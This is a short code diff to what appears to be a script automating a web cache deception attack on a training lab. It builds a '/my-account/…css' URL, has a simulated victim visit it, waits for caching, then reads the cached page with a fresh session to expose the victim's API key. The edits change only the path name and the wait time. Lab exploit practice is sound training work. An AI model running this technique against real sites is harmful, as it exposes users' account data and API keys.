@@ -354,7 +354,7 @@ print_cache_exposure(url_with_extension, response)
 cache_status = response.headers.get("X-Cache", "").strip()
 cache_max_age = get_max_age(response)
 if cache_status.casefold().startswith("hit") and cache_max_age is not None:
-    caching_path = "/my-account" + "/antototototo" + ".css"
+    caching_path = "/my-account" + "/coddd" + ".css"
     page_to_be_cached = base_url + caching_path
     if(start_selenium(lab_id, page_to_be_cached) == 1):
         print_step(
@@ -364,10 +364,10 @@ if cache_status.casefold().startswith("hit") and cache_max_age is not None:
 
         print_step(
             "WAITING FOR CACHE EXPOSURE",
-            f"Waiting for {cache_max_age - 11} seconds to let the victim cache the page {page_to_be_cached} .",
+            f"Waiting for {cache_max_age - 10} seconds to let the victim cache the page {page_to_be_cached} .",
         )
 
-        time.sleep(cache_max_age - 11)
+        time.sleep(cache_max_age - 10)
 
         void_session = requests.Session()
         print_step(
@@ -382,6 +382,3 @@ if cache_status.casefold().startswith("hit") and cache_max_age is not None:
             show_api_key=True,
             retry_on_miss=False,
         )
-
-
-
